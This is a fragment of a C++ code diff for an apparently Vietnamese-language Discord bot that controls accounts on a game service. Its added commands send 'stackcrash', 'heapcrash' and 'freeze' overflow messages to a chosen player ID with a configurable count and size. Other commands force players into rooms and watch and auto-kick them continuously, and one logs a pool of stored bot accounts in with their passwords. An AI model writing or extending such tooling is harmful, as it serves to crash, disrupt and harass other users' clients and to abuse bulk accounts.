+            mode = "overflow";
+            cnt = isAllDigits(argAt(2)) ? std::stoi(argAt(2)) : 120;
+            plen = isAllDigits(argAt(3)) ? std::stoi(argAt(3)) : 1024;
+            if (cmd == "stackcrash" || cmd == "sc") vec = "stack";
+            else if (cmd == "heapcrash" || cmd == "hc") vec = "heap";
+            else if (cmd == "freeze") vec = "freeze";
+            else if (!argAt(4).empty()) vec = argAt(4);
+        }
+        auto [ok, desc] = cpSendDirect(uin, mode, txt, cnt, plen, vec);
+        discordReply(token, chId, msgId, std::string(ok ? "[Cloud GitHub] Da gui `" : "[Cloud GitHub] Loi gui `") + desc + "` toi UID `" + uStr + "`.");
+        return;
+    }
+
+    if (cmd == "keocloud" || cmd == "kc" || cmd == "epcloud" || cmd == "ec" || cmd == "moicloud") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?keocloud <UID> [hat|chat|MapID|RoomID] [Ten phong]`"); return; }
+        std::string spec = argAt(2, "hat");
+        std::string title = tailAfter(spec);
+        discordRest(token, "POST", "/channels/" + chId + "/typing", json::object());
+        json r = cloudInviteUid(std::stoll(uStr), spec, title, envStr("MW_PASSWORD", ""));
+        if (r.value("ok", false)) {
+            discordReply(token, chId, msgId, "[Cloud GitHub] Da keo UID `" + uStr + "` vao phong Cloud `" + jstr(r, "room_id") + "`.");
+        } else {
+            discordReply(token, chId, msgId, "[Cloud GitHub] Loi keocloud: `" + jstr(r, "error", "failed") + "`.");
+        }
+        return;
+    }
+
+    if (cmd == "watch" || cmd == "theodoi" || cmd == "td" || cmd == "autokick" || cmd == "ak") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?watch <UID>`"); return; }
+        int64_t uin = std::stoll(uStr);
+        {
+            std::lock_guard<std::mutex> lk(gWatchMtx);
+            gWatchMap[uin] = {uin, chId, "", 0.0};
+        }
+        discordReply(token, chId, msgId, "[Watch GitHub] Dang theo doi & tu kick UID `" + uStr + "` 24/7.");
+        return;
+    }
+
+    if (cmd == "unwatch" || cmd == "huytheodoi" || cmd == "untd") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?unwatch <UID>`"); return; }
+        {
+            std::lock_guard<std::mutex> lk(gWatchMtx);
+            gWatchMap.erase(std::stoll(uStr));
+        }
+        discordReply(token, chId, msgId, "[Watch GitHub] Da huy theo doi UID `" + uStr + "`.");
+        return;
+    }
+
+    if (cmd == "watchlist" || cmd == "dstd" || cmd == "dangtheodoi" || cmd == "watches") {
+        std::string s;
+        {
+            std::lock_guard<std::mutex> lk(gWatchMtx);
+            for (const auto& [u, _] : gWatchMap) s += (s.empty() ? "`" : ", `") + std::to_string(u) + "`";
+        }
+        discordReply(token, chId, msgId, s.empty() ? "[Watch GitHub] Danh sach trong." : ("[Watch GitHub] Dang theo doi: " + s));
+        return;
+    }
+
+    if (cmd == "doitenbot" || cmd == "renamepool" || cmd == "renamebot") {
+        std::string baseName = rest.empty() ? "MiniBot" : rest;
+        discordRest(token, "POST", "/channels/" + chId + "/typing", json::object());
+        std::vector<PoolAccount> poolCopy;
+        { std::lock_guard<std::mutex> lk(gAuthMtx); poolCopy = gPool; }
+        int okCnt = 0;
+        std::string lines;
+        for (size_t i = 0; i < poolCopy.size(); ++i) {
+            const auto& acc = poolCopy[i];
+            std::string sessId = md5Hex(acc.devId + std::to_string((int64_t)nowSec()));
+            json body = {
+                {"mode", "uin"},
+                {"data", {{"uin", acc.uin}, {"passwd", acc.passwd}}},
+                {"attach", {{"env", CONFIG::ENV}, {"channel", CONFIG::CHANNEL}, {"app_version", CONFIG::APP_VER},
+                            {"device_id", acc.devId}, {"lang", CONFIG::LANG}, {"client_type", CONFIG::CLIENT_TYPE}, {"session_id", sessId}}}
+            };
+            json reg = acchmPost("auth/login", body, acc.devId, sessId);
+            if (!reg.is_object() || jint(reg, "code", -1) != 0) {
+                lines += "\n- `" + std::to_string(acc.uin) + "`: login_failed";
+                continue;
+            }
+            std::string tok = jstr(reg["data"]["authinfo"], "token");
+            std::string tryName = (i == 0) ? baseName : (baseName + std::to_string(i));
+            if (tryName.size() > 20) tryName = tryName.substr(0, 20);
+            int64_t code = -1;
+            bool ok = acchmRenameWs(acc.uin, tok, acc.devId, tryName, code);
+            if (ok) ++okCnt;
+            lines += "\n- `" + std::to_string(acc.uin) + "` -> **" + (ok ? tryName : ("ERR(" + std::to_string(code) + ")")) + "**";
+            sleepMs(200);
+        }
+        discordReply(token, chId, msgId, "**[Cloud GitHub] Doi ten Pool Bot (`" + std::to_string(okCnt) + "/" + std::to_string(poolCopy.size()) + "`):**" + lines);
         return;
     }
 
@@ -1875,8 +2494,10 @@ int main(int argc, char* argv[]) {
         httpThread = std::thread([httpPort, &stopFlag]() { runHealthServer(httpPort, stopFlag); });
     }
     std::thread discordThread;
+    std::thread watchThread;
     if (!discordToken.empty() && !runOnce) {
         discordThread = std::thread([discordToken, &stopFlag]() { runDiscordBotLoop(discordToken, stopFlag); });
+        watchThread = std::thread([discordToken, &stopFlag]() { runWatchLoop(discordToken, stopFlag); });
     }
 
     double startTs = nowSec();
@@ -2017,6 +2638,7 @@ int main(int argc, char* argv[]) {
     }
 
     stopFlag.store(true);
+    if (watchThread.joinable()) watchThread.join();
     if (discordThread.joinable()) discordThread.join();
     if (httpThread.joinable()) httpThread.join();
     cpCloseUnlocked();
